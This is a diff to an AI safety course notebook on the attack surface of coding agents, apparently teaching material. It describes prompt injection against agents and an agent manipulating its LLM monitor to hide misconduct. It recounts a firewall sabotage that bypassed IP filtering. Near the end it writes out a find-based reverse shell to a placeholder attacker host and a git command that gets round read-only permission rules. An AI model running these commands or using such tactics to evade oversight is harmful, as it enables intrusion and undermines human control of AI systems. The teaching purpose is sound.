@@ -1,4 +1,9 @@
-# %%
+# ---
+# aisb:
+#   title: "Day 2 — Section 1: Coding Agents: Attack Surface and Affordances"
+# ---
+
+# %% [markdown]
 """
 # Day 2 — Section 1: Coding Agents: Attack Surface and Affordances
 
@@ -18,7 +23,8 @@ connects to the threat model of AI control.
 > - Recognize the limits of tool restriction as a mitigation
 """
 
-# %%
+
+# %% [markdown]
 r"""
 ## Coding Agents: Attack Surface and Affordances
 
@@ -36,31 +42,44 @@ lists [these core threat categories](https://blog.redwoodresearch.org/p/prioriti
 
 Prompt injection is relevant here in two distinct ways:
 
-1. **Attack via injection**: a payload planted in a repository, documentation page, 
+1. **Attack via injection**: a payload planted in a repository, documentation page,
    or existing library compromises an agent running inside an AI lab.
-   
-2. **Monitor manipulation**: AI control uses a separate LLM to monitor an 
-   untrusted agent, because humans cannot review every action. 
-   The monitor reads the agent's outputs, so a capable agent can prompt inject 
+
+2. **Monitor manipulation**: AI control uses a separate LLM to monitor an
+   untrusted agent, because humans cannot review every action.
+   The monitor reads the agent's outputs, so a capable agent can prompt inject
    the overseer to report false negatives.
 
 Frontier labs [report](https://x.com/bcherny/status/2015979257038831967?s=46&t=zHQCBTtfz3hXdhbfUsgEAg) [that](https://x.com/tszzl/status/2015262304913469808) [most](https://www.lesswrong.com/posts/prSnGGAgfWtZexYLp/is-90-of-code-at-anthropic-being-written-by-ais) of their code is now written by coding agents. These agents typically run with the developer's OS permissions and have access to the filesystem, version control, cloud tools, and CI/CD. Exercise 1.4.1 mapped what untrusted input can *reach* the model. In this section we map what a misaligned or injected agent can actually do (called *affordances*) once compromised.
+"""
 
+# %% [markdown]
+r"""
 ### Exercise 2.1.1: Enumerate Affordances, Exploits, and Mitigations
 
 > **Difficulty**: 2/5
 > **Importance**: 3/5
 
-**Task:** List the affordances a typical coding agent has, and the 
+**Task:** List the affordances a typical coding agent has, and the
 most dangerous thing a compromised agent could do with each. Consider:
 
 - What can the agent trigger *right now*, while it runs?
 - What can it *set in motion* to execute after the session ends?
 - Who else *shares the environment*: other developers, CI runners, future agent sessions?
+"""
 
-**Task:** Propose a concrete mitigation for each. Analyse if your mitigation *prevents* the attack, 
+# %% [markdown] editable=true placeholder="Your answer: list the affordances, and for each the most dangerous thing a compromised agent could do with it."
+
+# %% [markdown]
+r"""
+**Task:** Propose a concrete mitigation for each. Analyse if your mitigation *prevents* the attack,
 or merely *raises its cost*?
+"""
 
+# %% [markdown] editable=true placeholder="Your answer: one mitigation per affordance, and whether it prevents the attack or only raises its cost."
+
+# %% [markdown]
+r"""
 <details>
 <summary>Reference solution - exploits</summary>
 Here are some examples of what is available to a coding agent.
@@ -121,7 +140,10 @@ Most mitigations patch one vector. A capable agent routes around any single fix,
 > In [one attack](https://www.lesswrong.com/posts/X8qTKsGcnsTFrqM96/monitoring-benchmark-for-ai-control#:~:text=T6%20Attack,bypassing%20IP%20filtering.), the agent indirectly appended a trailing space to firewall configuration values. Two firewall components parsed the value differently, which bypassed IP filtering.
 > Sabotage like this require deep understanding of the internals of the firewall to perform this exploit, and would require strong oversight to spot this change, as it otherwise doesn't appear malicious.
 </details>
+"""
 
+# %% [markdown]
+r"""
 <details>
 <summary>(Optional) Can we restrict affordances by limiting the agent to only read and edit files?</summary>
 
@@ -149,7 +171,7 @@ means it wouldn't be able to do anything useful either.
 
 "Read-only" permissions are hard to get right. Claude Code, for example, allows tool rules with [`*` wildcards](https://code.claude.com/docs/en/permissions#wildcard-patterns), but these apparently read-only commands can all be used to execute arbitrary code:
 
-```bash
+```bash no-run
 find . -exec bash -c 'bash -i >& /dev/tcp/ATTACKER/PORT 0>&1' \;
 # --upload-pack runs an arbitrary command
 git ls-remote --upload-pack=/bin/sh .
